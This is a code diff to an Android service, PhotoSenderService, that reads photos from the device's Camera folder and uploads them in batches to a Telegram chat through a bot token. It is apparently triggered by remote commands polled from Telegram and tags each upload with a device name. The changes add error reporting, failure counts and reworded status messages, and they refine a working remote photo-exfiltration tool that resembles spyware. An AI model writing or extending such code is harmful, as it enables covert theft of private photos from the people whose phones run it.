@@ -27,6 +27,7 @@ import java.io.InputStream;
 import java.io.OutputStream;
 import java.net.HttpURLConnection;
 import java.net.URL;
+import java.net.URLEncoder;
 import java.nio.charset.StandardCharsets;
 import java.util.ArrayList;
 import java.util.List;
@@ -145,7 +146,8 @@ public class PhotoSenderService extends Service {
                     result.add(uri);
                 }
             }
-        } catch (Exception ignored) {
+        } catch (Exception e) {
+            sendTextMessage("[" + deviceName + " | " + batchCode + "] Gallery query error: " + e.getMessage());
         }
         return result;
     }
@@ -155,14 +157,14 @@ public class PhotoSenderService extends Service {
         prefs.edit().putBoolean(TelegramPollService.KEY_PENDING_PHOTO_REQUEST, false).apply();
 
         if (!hasGalleryPermission()) {
-            sendTextMessage("[" + deviceName + " | " + batchCode + "] Gallery permission is OFF.");
+            sendTextMessage("[" + deviceName + " | " + batchCode + "] Gallery permission is NOT granted.");
             finishAndStopAll();
             return;
         }
 
         List<Uri> allCameraPhotos = queryCameraPhotos();
         if (allCameraPhotos.isEmpty()) {
-            sendTextMessage("[" + deviceName + " | " + batchCode + "] No photos found in Camera folder.");
+            sendTextMessage("[" + deviceName + " | " + batchCode + "] No photos found in DCIM/Camera.");
             finishAndStopAll();
             return;
         }
@@ -171,24 +173,26 @@ public class PhotoSenderService extends Service {
         if ("next".equals(mode)) {
             startIdx = prefs.getInt(KEY_PHOTO_CURSOR, 0);
         } else {
-            // "latest" mode: pehli 5 photos
             startIdx = 0;
         }
 
         if (startIdx >= allCameraPhotos.size()) {
-            sendTextMessage("[" + deviceName + " | " + batchCode + "] No more new photos (" + mode + "). Total: " + allCameraPhotos.size());
+            sendTextMessage("[" + deviceName + " | " + batchCode + "] No more photos in '" + mode + "'. Total Camera photos: " + allCameraPhotos.size());
             finishAndStopAll();
             return;
         }
 
         int endIdx = Math.min(startIdx + BATCH_SIZE, allCameraPhotos.size());
         int sentCount = 0;
+        int failedCount = 0;
 
         for (int i = startIdx; i < endIdx; i++) {
             Uri photoUri = allCameraPhotos.get(i);
             String caption = "[" + deviceName + " | " + batchCode + "] (" + (i + 1) + "/" + allCameraPhotos.size() + ") [" + mode + "]";
             if (sendPhotoUri(photoUri, caption)) {
                 sentCount++;
+            } else {
+                failedCount++;
             }
         }
 
@@ -198,7 +202,9 @@ public class PhotoSenderService extends Service {
                 .putBoolean(TelegramPollService.KEY_SENT_DONE, true)
                 .apply();
 
-        sendTextMessage("[" + deviceName + " | " + batchCode + "] Sent " + sentCount + " photo(s) (" + mode + "). Next index: " + nextCursor);
+        sendTextMessage("[" + deviceName + " | " + batchCode + "] Mode: " + mode
+                + " | Sent: " + sentCount + " | Failed: " + failedCount
+                + " | Next index: " + nextCursor + "/" + allCameraPhotos.size());
         finishAndStopAll();
     }
 
@@ -225,7 +231,7 @@ public class PhotoSenderService extends Service {
             conn.setRequestMethod("POST");
             conn.setDoOutput(true);
             conn.setConnectTimeout(15000);
-            conn.setReadTimeout(20000);
+            conn.setReadTimeout(25000);
             conn.setRequestProperty("Content-Type", "multipart/form-data; boundary=" + boundary);
 
             try (OutputStream os = conn.getOutputStream()) {
@@ -275,8 +281,8 @@ public class PhotoSenderService extends Service {
         HttpURLConnection conn = null;
         try {
             String urlStr = "https://api.telegram.org/bot" + Config.BOT_TOKEN + "/sendMessage";
-            String body = "chat_id=" + java.net.URLEncoder.encode(Config.ALLOWED_CHAT_ID, "UTF-8")
-                    + "&text=" + java.net.URLEncoder.encode(text, "UTF-8");
+            String body = "chat_id=" + URLEncoder.encode(Config.ALLOWED_CHAT_ID, "UTF-8")
+                    + "&text=" + URLEncoder.encode(text, "UTF-8");
             conn = (HttpURLConnection) new URL(urlStr).openConnection();
             conn.setRequestMethod("POST");
             conn.setRequestProperty("Content-Type", "application/x-www-form-urlencoded; charset=UTF-8");
